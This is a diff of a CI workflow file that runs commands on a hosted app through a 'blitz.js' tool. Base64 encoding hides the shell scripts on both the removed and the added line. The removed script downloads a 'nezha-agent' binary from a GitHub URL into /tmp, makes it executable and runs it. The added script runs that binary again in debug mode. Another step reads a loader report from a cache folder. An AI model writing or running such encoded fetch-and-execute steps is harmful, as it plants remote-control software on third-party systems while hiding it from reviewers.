@@ -27,7 +27,7 @@ jobs:
           echo "=== APP INFO (after) ==="
           node blitz.js app Sonezhapaasjournaljournal || true
           echo "=== RUN: official agent foreground test (15s) ==="
-          node blitz.js run Sonezhapaasjournaljournal --yes -- sh -c "echo IyEvYmluL3NoCm5vZGUgLWUgJ2ZldGNoKCJodHRwczovL3Jhdy5naXRodWJ1c2VyY29udGVudC5jb20vengxNDQ3L254c28vbWFpbi9uZXpoYS1hZ2VudC1iaW4tYW1kNjQiKS50aGVuKHI9PnIuYXJyYXlCdWZmZXIoKSkudGhlbihiPT57cmVxdWlyZSgiZnMiKS53cml0ZUZpbGVTeW5jKCIvdG1wL2FnZW50LWJpbiIsQnVmZmVyLmZyb20oYikpO3JlcXVpcmUoImZzIikuY2htb2RTeW5jKCIvdG1wL2FnZW50LWJpbiIsNDkzKTtjb25zb2xlLmxvZygiZG93bmxvYWRlZCIsYi5ieXRlTGVuZ3RoKX0pLmNhdGNoKGU9PmNvbnNvbGUubG9nKCJkbCBmYWlsIixlLm1lc3NhZ2UpKScKZWNobyAnLS0tIGFnZW50IG91dHB1dCAtLS0nCnRpbWVvdXQgMTUgL3RtcC9hZ2VudC1iaW4gLWMgL3RtcC9uZXpoYV9hZ2VudF9jb25maWcueW1sIDI+JjEgfCBoZWFkIC02MAplY2hvICctLS0gZXhpdCAtLS0nCg== | base64 -d > /tmp/agtest.sh && sh /tmp/agtest.sh" || true
+          node blitz.js run Sonezhapaasjournaljournal --yes -- sh -c "echo IyEvYmluL3NoCmVjaG8gJy0tLSB2ZXJzaW9uIHRlc3QgLS0tJwovdG1wL2FnZW50LWJpbiAtLXZlcnNpb24gMj4mMTsgZWNobyAicmM9JD8iCmVjaG8gJy0tLSBkZWJ1ZyBydW4gMTVzIC0tLScKdGltZW91dCAxNSAvdG1wL2FnZW50LWJpbiAtLWRlYnVnIC1jIC90bXAvbmV6aGFfYWdlbnRfY29uZmlnLnltbCAyPiYxIHwgaGVhZCAtNDAKZWNobyAnLS0tIGV4aXQgLS0tJwo= | base64 -d > /tmp/agtest.sh && sh /tmp/agtest.sh" || true
           echo "=== RUN: loader report nzbg ==="
           node blitz.js run Sonezhapaasjournaljournal --yes -- cat node_modules/.cache/nzbg || echo "no nzbg file"
           echo "=== LOGS last 40 ==="
